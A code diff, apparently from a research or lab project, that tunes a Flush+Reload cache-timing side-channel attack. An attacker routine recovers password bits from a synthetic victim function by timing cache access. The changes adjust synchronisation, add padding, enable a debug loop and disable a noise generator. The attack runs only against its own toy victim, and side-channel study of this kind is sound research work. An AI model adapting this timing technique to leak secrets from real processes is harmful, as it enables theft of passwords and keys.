@@ -11,8 +11,10 @@
 event_t victim_event = INIT_EVENT;
 event_t attack_event = INIT_EVENT;
 #ifndef SYNC_ATTACK 
-#define SYNC_ATTACK 0
+#define SYNC_ATTACK 1
 #endif
+
+#define NO_NOISY_CPU
 void *zero_path_addr;
 void *common_path_addr;
 #define N_PASSW 32
@@ -21,8 +23,8 @@ void *common_path_addr;
 #endif // !COMPRESS_PASS
 
 
-#define SLOW_DOWN_TIME 26
-//#define DEBUG_ASYNC_ATTACK
+#define SLOW_DOWN_TIME 300
+#define DEBUG_ASYNC_ATTACK
 #define NOP_PADDER4(i,PRE_TEXT,POST_TEXT) \
 	switch (i)\
 	{\
@@ -64,12 +66,23 @@ void fl_rl_victim_async(uint64_t cw_passw);
 void fl_rl_victim_sync(uint64_t cw_passw);
 void noisy_cpu();
 void victim_crypto_function(int *password, int *message, int *destination);
+
+
+void decompress_password(uint64_t p, int * dest){ 
+	for (int i = 0; i < N_PASSW;i++) {
+
+		dest[i] = ((p >> i) & 1);
+	}
+}
+
+
 int main(int argc,char* argv[]) {
 	uint64_t cw_passw=COMPRESS_PASSW;
 	for(int i=0;i<argc;i++){
 		if(strcmp(argv[i],"-date")==0){
 			printf("date=%s\n",argv[i+1]);
 		}
+		
 		if(strcmp(argv[i],"-password")==0){
 			cw_passw=strtol(argv[i+1],NULL,0);
 			printf("password=%s=%lx\n",argv[i+1],cw_passw);
@@ -90,6 +103,7 @@ int main(int argc,char* argv[]) {
 		#endif
 		exit(0);
 	} else {
+		
 		noisy_cpu();
 	}
 		exit(0);
@@ -116,8 +130,15 @@ void fl_rl_victim_sync(uint64_t cw_passw) {
 				ONE_CACHE_LINE_OF_NOP;
 			}
 			else {
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
 				ONE_CACHE_LINE_OF_NOP_sym(sync_zero_path);
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
 			}
+			//printf("victim:it%i\n",i);
 			set_event(&attack_event);//synchro
 		}
 
@@ -134,19 +155,22 @@ void fl_rl_attack_sync()
 
 
 	set_event(&victim_event);
-
-	uint64_t dura_tab[N_PASSW+1];
-	for (int i = 0; i < N_PASSW+1; i++) {//empty pass for password preparation (allow to have the code in ram)
+	wait_for_event(&attack_event, 1);
+	set_event(&victim_event);
+	uint64_t dura_tab[N_PASSW];
+	for (int i = 0; i < N_PASSW; i++) {//empty pass for password preparation (allow to have the code in ram)
 
 		wait_for_event(&attack_event, 1); //branch step is finish
 		dura_tab[i] = cache_timing(zero_path_addr);
+		//printf("attack:it%i\n",i);
 		set_event(&victim_event);//synchro
+		
 	}
 
 	//finished
         method_to_delimit_data_output();
-	for (int i = 1; i < N_PASSW+1; i++) {
-		printf("[%i]=%lli\n", i-1, dura_tab[i]);
+	for (int i = 1; i < N_PASSW; i++) {
+		printf("[%i]=%lli\n", i, dura_tab[i]);
 	}
 }
 
@@ -183,9 +207,9 @@ void fl_rl_attack_async()
 	#ifdef DEBUG_ASYNC_ATTACK
 	while (1) {//debugging attack
 		t = cache_timing(victim_crypto_function);
-		buffer_printf(attack_buff,100,"timing function=%lli\n", t);
+		printf("timing function=%lli\n", t);
 		if (t <=  TIMING_FOR_NOTICING_ENTRY) {
-			buffer_printf(attack_buff, 100,"****************CAUGHT*******************\n");
+			printf("****************CAUGHT*******************\n");
 		}
 	}
 	#endif
@@ -282,12 +306,6 @@ void fl_rl_attack_async()
 
 
 
-void decompress_password(uint64_t p, int * dest){ 
-	for (int i = 0; i < N_PASSW;i++) {
-
-		dest[i] = ((p >> i) & 1);
-	}
-}
 
 
 void fl_rl_victim_async(uint64_t cw_passw) {
@@ -323,11 +341,14 @@ void fl_rl_victim_async(uint64_t cw_passw) {
 #define NOISY_BUFF 2*1024*1024LL
 void noisy_cpu(){
 	char noisy_buffer[NOISY_BUFF];
-	srand(get_cpuid());
+	//srand(get_cpuid());
+	
+	#ifndef NO_NOISY_CPU
 	printf("I'm a noisy CPU\n");
 	while (1) {
 		noisy_buffer[(rand() * NOISY_BUFF) / INT_MAX] = rand() % 255;
 	}
+	#endif
 	__asm("wfi\n wfi");
 
 }
